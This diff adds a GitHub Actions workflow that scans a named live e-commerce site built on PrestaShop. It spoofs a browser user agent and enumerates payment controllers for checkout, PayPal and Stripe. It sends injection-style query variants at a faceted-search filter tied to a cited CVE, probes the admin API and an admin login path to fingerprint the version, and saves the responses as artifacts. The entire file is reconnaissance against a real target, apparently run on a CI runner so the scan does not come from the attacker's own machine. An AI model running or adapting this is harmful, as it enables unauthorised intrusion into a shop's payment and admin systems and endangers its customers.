@@ -1,0 +1,51 @@
+name: ps9v2
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: cap
+        run: |
+          set -x
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36'
+          J='https://subsonic.com'
+          echo "=== ip ==="; curl -s --max-time 10 https://ifconfig.me/ip; echo
+          echo "=== ps_checkout controllers (GET) ==="
+          for c in expressCheckout validate createOrder paymentOptions confirmOrder cancelOrder updateOrder getPaymentOptions; do
+            code=$(curl -s -A "$UA" -o /tmp/o -w '%{http_code}' --max-time 15 "$J/index.php?fc=module&module=ps_checkout&controller=$c")
+            sz=$(wc -c </tmp/o); echo "pscheckout/$c GET=$code size=$sz"
+          done
+          echo "=== paypal controllers (GET) ==="
+          for c in expressCheckout ecInit; do
+            code=$(curl -s -A "$UA" -o /tmp/o -w '%{http_code}' --max-time 15 "$J/index.php?fc=module&module=paypal&controller=$c"); echo "paypal/$c GET=$code size=$(wc -c </tmp/o)"
+          done
+          echo "=== ps_facetedsearch CVE-2026-54159 surface: slider price/weight filters on category ==="
+          # normal category baseline
+          curl -s -A "$UA" -o /tmp/cat0 -w 'cat0=%{http_code} size=%{size_download}\n' --max-time 20 "$J/fr/7-chaises-gaming"
+          # inject into price slider facet (various param shapes)
+          for q in '?q=Prix%5B0-1000%5D' '?q=Prix-%5B0-1000%5D' '?price%5B0-1000%5D' '?q=prix'; do
+            curl -s -A "$UA" -o /tmp/fc -w "facet$q=%{http_code} size=%{size_download}\n" --max-time 20 "$J/fr/7-chaises-gaming$q"
+          done
+          echo "=== facetedsearch ajax controller (POST) ==="
+          curl -s -A "$UA" -D /tmp/fh -o /tmp/fb -w 'fsajax=%{http_code} size=%{size_download}\n' --max-time 20 -X POST -H 'X-Requested-With: XMLHttpRequest' -H 'Content-Type: application/x-www-form-urlencoded' --data 'action=getCriterias&id_category=7' "$J/index.php?fc=module&module=ps_facetedsearch&controller=ajax"
+          head -c 300 /tmp/fb; echo
+          echo "=== stripe_official endpoints from #14475 ==="
+          for c in createIntent createElements getClientSecret calculateShipping webhook; do
+            code=$(curl -s -A "$UA" -o /tmp/o -w '%{http_code}' --max-time 15 "$J/index.php?fc=module&module=stripe_official&controller=$c"); echo "stripe/$c GET=$code size=$(wc -c </tmp/o)"
+            code=$(curl -s -A "$UA" -o /tmp/o -w '%{http_code}' --max-time 15 -X POST --data 'x=1' "$J/index.php?fc=module&module=stripe_official&controller=$c"); echo "stripe/$c POST=$code size=$(wc -c </tmp/o)"
+          done
+          echo "=== PS9 admin-api base behavior recheck ==="
+          curl -s -A "$UA" -H 'Accept: application/ld+json' -o /tmp/ap -w 'adminapi_root=%{http_code}\n' --max-time 15 "$J/admin-api/"
+          head -c 200 /tmp/ap; echo
+          echo "=== version confirm via admin login assets ==="
+          curl -s -A "$UA" -o /tmp/al --max-time 20 "$J/admin2026/index.php/login"; grep -oE '9\.[0-9]+\.[0-9]+' /tmp/al | sort -u | head
+      - uses: actions/upload-artifact@v4
+        with:
+          name: ps9v2
+          path: |
+            /tmp/fb
+            /tmp/fc
+            /tmp/ap
+            /tmp/al
